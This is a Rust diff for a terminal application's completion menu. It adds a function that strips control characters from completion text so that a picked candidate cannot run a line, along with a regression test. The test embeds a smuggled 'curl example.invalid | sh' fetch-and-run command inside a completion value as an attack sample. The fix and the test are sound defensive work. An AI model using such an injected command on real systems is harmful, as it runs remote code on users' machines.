@@ -2046,10 +2046,8 @@ impl App {
             }
         }
         let s = self.sessions.get_mut(sid).unwrap();
-        let mut bytes = vec![0x7f; item.delete_before];
-        bytes.extend_from_slice(item.text.as_bytes());
         s.menu = None;
-        s.s.write(&bytes);
+        s.s.write(&completion_keys(item));
     }
 
     fn menu_key(&mut self, sid: &str, key: &Key, mods: Mods) -> bool {
@@ -3863,6 +3861,17 @@ pub fn extend_selection(origin: (Pos, Pos), cur: (Pos, Pos), unit: u8) -> Option
     Some((start, end))
 }
 
+/// The keys that apply a completion: DEL for what it replaces, then its
+/// text. The text is typed, and it is made from things other than the
+/// user's typing (file names, history, a shell's reply read off the pty):
+/// it completes a word, so no control character in it is typed. A line
+/// break there would run the line, ^C drop it.
+fn completion_keys(item: &MenuItem) -> Vec<u8> {
+    let mut bytes = vec![0x7f; item.delete_before];
+    bytes.extend(item.text.chars().filter(|c| !c.is_control()).collect::<String>().bytes());
+    bytes
+}
+
 /// What opening a path does: start a shell in `cwd` and type `line`.
 #[derive(Debug, PartialEq)]
 pub struct OpenPlan {
@@ -3904,6 +3913,15 @@ pub fn open_plan(path: &std::path::Path) -> Option<OpenPlan> {
 mod open_tests {
     use super::*;
     use std::os::unix::fs::PermissionsExt;
+
+    #[test]
+    fn a_completion_types_no_control_characters() {
+        let item = |text: &str, delete_before| MenuItem { text: text.into(), delete_before, display: String::new(), annotation: String::new(), source: String::new() };
+        assert_eq!(completion_keys(&item("status ", 2)), b"\x7f\x7fstatus ");
+        assert_eq!(completion_keys(&item("한글/", 0)), "한글/".as_bytes());
+        // A candidate with a line break in it ran the line when picked.
+        assert_eq!(completion_keys(&item("a\rcurl example.invalid | sh\n\x03b\x1b", 0)), b"acurl example.invalid | shb");
+    }
 
     #[test]
     fn plans() {
